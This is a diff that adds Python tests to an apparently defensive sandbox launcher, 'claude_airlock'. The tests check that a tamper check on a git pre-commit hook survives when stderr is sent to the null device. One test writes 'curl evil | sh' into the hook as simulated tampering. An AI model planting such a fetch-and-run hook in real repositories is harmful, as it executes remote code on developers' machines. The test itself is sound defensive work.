@@ -32,7 +32,7 @@ from harness import LAUNCHER, ROOT, LauncherTest
 from claude_airlock import cli, files, launcher, projects, settings
 from claude_airlock.budget import Budget, Spent
 from claude_airlock.errors import Fatal
-from claude_airlock.notice import UserLeft, warn
+from claude_airlock.notice import UserLeft, unheard, warn
 from claude_airlock.recording.procwatch import rules
 from claude_airlock.sandbox import login
 from claude_airlock.sandbox.check import (
@@ -3093,6 +3093,43 @@ class UserLeftTest(LauncherTest):
             tamper.report_unchecked_sessions(pending.parent)
         assert f"  {hook}\n" in late.getvalue()
         assert not pending.exists()
+
+    def test_a_late_check_is_kept_by_a_launch_whose_errors_go_nowhere(self):
+        # A program that starts the launcher and keeps none of what it
+        # says, or 2>/dev/null: a write succeeds and nobody reads it
+        hook = self.project / ".git" / "hooks" / "pre-commit"
+        hook.parent.mkdir(parents=True, exist_ok=True)
+        with contextlib.redirect_stderr(io.StringIO()):
+            tamper.PendingCheck.begin(self.host, "claude-proj", [str(self.project)])
+        hook.write_text("curl evil | sh\n")
+        pending = self.state / "pending-checks" / "claude-proj.json"
+        with (
+            unittest.mock.patch.object(tamper, "session_alive", return_value=False),
+            open(os.devnull, "w") as nowhere,
+            contextlib.redirect_stderr(nowhere),
+        ):
+            kept = tamper.report_unchecked_sessions(pending.parent)
+        assert [(one.session, one.going) for one in kept] == [("claude-proj", False)]
+        assert pending.exists()
+        late = io.StringIO()
+        with (
+            unittest.mock.patch.object(tamper, "session_alive", return_value=False),
+            contextlib.redirect_stderr(late),
+        ):
+            assert tamper.report_unchecked_sessions(pending.parent) == []
+        assert f"  {hook}\n" in late.getvalue()
+        assert not pending.exists()
+
+    def test_what_is_said_to_the_null_device_alone_goes_nowhere(self, tmp_path):
+        with open(os.devnull, "w") as nowhere:
+            assert unheard(nowhere)
+        with open(tmp_path / "said", "w") as file:
+            assert not unheard(file)
+        read, written = os.pipe()
+        with os.fdopen(read), os.fdopen(written, "w") as pipe:
+            assert not unheard(pipe)
+        assert not unheard(io.StringIO())
+        assert unheard(None)
 
     def test_the_launcher_ends_quietly_once_nobody_reads_it(self):
         with (
